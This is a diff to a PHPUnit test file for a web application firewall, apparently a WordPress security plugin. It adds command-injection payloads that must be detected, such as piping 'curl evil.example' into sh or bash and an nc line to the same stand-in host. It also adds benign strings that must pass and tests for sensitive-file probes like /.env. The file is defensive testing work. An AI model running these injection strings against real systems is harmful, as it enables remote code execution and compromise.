@@ -6,12 +6,24 @@
  */
 
 use PHPUnit\Framework\TestCase;
+use TowerHound\Firewall\Inspection;
 use TowerHound\Firewall\Rules;
 
 /**
  * Attack payloads must match; ordinary input must not.
  */
 final class FirewallRulesTest extends TestCase {
+
+	/**
+	 * First match of the built-in rules in a request.
+	 *
+	 * @param array $request Parts of the request, see Inspection::run().
+	 * @return array|null
+	 */
+	private function match( array $request ) {
+		$matches = ( new Inspection( Rules::built_in() ) )->run( $request + array( 'agent' => '', 'path' => '/', 'query' => array(), 'body' => array(), 'json' => array() ) );
+		return $matches ? $matches[0] : null;
+	}
 
 	/**
 	 * Attack payloads with the category they belong to.
@@ -53,6 +65,19 @@ final class FirewallRulesTest extends TestCase {
 			array( '<?php system("id"); ?>', 'rce' ),
 			array( ';wget http://evil.example/x.sh', 'rce' ),
 			array( '$(curl http://evil.example)', 'rce' ),
+			array( ';curl evil.example|sh', 'rce' ),
+			array( ';curl evil.example;', 'rce' ),
+			array( '\';curl evil.example\'', 'rce' ),
+			array( '";curl evil.example"', 'rce' ),
+			array( '|curl evil.example|bash', 'rce' ),
+			array( ';wget evil.example&&x', 'rce' ),
+			array( ';curl evil.example&', 'rce' ),
+			array( '`curl evil.example`', 'rce' ),
+			array( '$x;nc evil.example>x', 'rce' ),
+			array( '\';id;\'', 'rce' ),
+			array( '";id;"', 'rce' ),
+			array( ';id;#', 'rce' ),
+			array( 'x\';id;\'', 'rce' ),
 			array( 'O:8:"stdClass":0:{}', 'rce' ),
 			array( '${jndi:ldap://evil.example/a}', 'rce' ),
 		);
@@ -84,6 +109,11 @@ final class FirewallRulesTest extends TestCase {
 			array( 'user@example.com' ),
 			array( '12345' ),
 			array( 'Click on "Save" to continue' ),
+			array( 'Skills: Java; Python; Perl' ),
+			array( 'Tools: git; curl; wget; bash.' ),
+			array( 'name;id;email' ),
+			array( '"name";"id";"price"' ),
+			array( 'See; curl example, wget.' ),
 		);
 	}
 
@@ -94,7 +124,7 @@ final class FirewallRulesTest extends TestCase {
 	 * @param string $category Expected category.
 	 */
 	public function test_attack_is_matched( $payload, $category ) {
-		$hit = Rules::match( $payload, Rules::parameter_rules() );
+		$hit = $this->match( array( 'body' => array( 'q' => $payload ) ) );
 		$this->assertNotNull( $hit, $payload );
 		$this->assertSame( $category, $hit['category'], $payload );
 	}
@@ -105,20 +135,20 @@ final class FirewallRulesTest extends TestCase {
 	 * @param string $value Ordinary input.
 	 */
 	public function test_benign_input_passes( $value ) {
-		$this->assertNull( Rules::match( $value, Rules::parameter_rules() ), $value );
+		$this->assertNull( $this->match( array( 'body' => array( 'q' => $value ) ) ), $value );
 	}
 
 	public function test_attack_tool_user_agent() {
-		$this->assertNotNull( Rules::match( 'sqlmap/1.7.2#stable (https://sqlmap.org)', Rules::agent_rules() ) );
-		$this->assertNull( Rules::match( 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36', Rules::agent_rules() ) );
+		$this->assertNotNull( $this->match( array( 'agent' => 'sqlmap/1.7.2#stable (https://sqlmap.org)' ) ) );
+		$this->assertNull( $this->match( array( 'agent' => 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0 Safari/537.36' ) ) );
 	}
 
 	public function test_sensitive_file_probe() {
-		$this->assertNotNull( Rules::match( '/.env', Rules::path_rules() ) );
-		$this->assertNotNull( Rules::match( '/wp-config.php.bak', Rules::path_rules() ) );
-		$this->assertNotNull( Rules::match( '/.git/config', Rules::path_rules() ) );
-		$this->assertNull( Rules::match( '/blog/2026/12/hello-world/', Rules::path_rules() ) );
-		$this->assertNull( Rules::match( '/wp-json/wp/v2/posts', Rules::path_rules() ) );
+		$this->assertNotNull( $this->match( array( 'path' => '/.env' ) ) );
+		$this->assertNotNull( $this->match( array( 'path' => '/wp-config.php.bak' ) ) );
+		$this->assertNotNull( $this->match( array( 'path' => '/.git/config' ) ) );
+		$this->assertNull( $this->match( array( 'path' => '/blog/2026/12/hello-world/' ) ) );
+		$this->assertNull( $this->match( array( 'path' => '/wp-json/wp/v2/posts' ) ) );
 	}
 
 	/**
@@ -131,8 +161,7 @@ final class FirewallRulesTest extends TestCase {
 			'<a onload ', '<a onload', 'javascript:a ', 'javascript:', '../', '../a', '/etc', '/etc/', '..//', '/./', 'etc/./', '` ', '$(', 'O:1:"a', '/*', '/* ', 'document ', 'eval( ', '${ ',
 			'/wp-config.php', '/.env.a', 'data:', "\0", '%25',
 		);
-		$rules  = array_merge( Rules::parameter_rules(), Rules::path_rules(), Rules::agent_rules() );
-		$rules  = array_column( $rules, null, 2 ); // Each pattern once.
+		$rules  = Rules::built_in();
 		$took   = array();
 		foreach ( $starts as $start ) {
 			foreach ( array( $start, $start . str_repeat( ' ', 300 ), $start . str_repeat( 'a', 300 ), $start . str_repeat( ' ', $size ), $start . str_repeat( 'a', $size ), $start . str_repeat( '1', $size ) ) as $unit ) {
@@ -141,7 +170,7 @@ final class FirewallRulesTest extends TestCase {
 					foreach ( $rules as $rule ) {
 						$milliseconds = $this->time( $text . $end, $rule );
 						if ( $milliseconds > 100 ) {
-							$took[] = $rule[0] . ' on ' . substr( $unit, 0, 20 ) . $end . ': ' . $milliseconds;
+							$took[] = $rule['id'] . ' on ' . substr( $unit, 0, 20 ) . $end . ': ' . $milliseconds;
 						}
 					}
 				}
@@ -161,7 +190,9 @@ final class FirewallRulesTest extends TestCase {
 		$best = INF;
 		for ( $i = 0; $i < 3 && $best > 100; $i++ ) {
 			$began = microtime( true );
-			Rules::match( $text, array( $rule ) );
+			foreach ( Rules::texts( $text ) as $form ) {
+				$this->assertNotFalse( Rules::find( $rule['conditions'][0]['pattern'], $form ), $rule['id'] );
+			}
 			$best = min( $best, 1000 * ( microtime( true ) - $began ) );
 		}
 		return $best;
@@ -171,8 +202,7 @@ final class FirewallRulesTest extends TestCase {
 		$old = (string) ini_get( 'pcre.backtrack_limit' );
 		ini_set( 'pcre.backtrack_limit', '10' );
 		try {
-			$hit = Rules::match( str_repeat( 'ab', 1000 ) . 'c.', array( array( 'x', 'x', '/(*NO_JIT)(?:a|b|ab)*c$/' ) ) );
-			$this->assertSame( Rules::LIMIT, $hit['category'] );
+			$this->assertFalse( Rules::find( '/(*NO_JIT)(?:a|b|ab)*c$/', str_repeat( 'ab', 1000 ) . 'c.' ) );
 		} finally {
 			ini_set( 'pcre.backtrack_limit', $old );
 		}
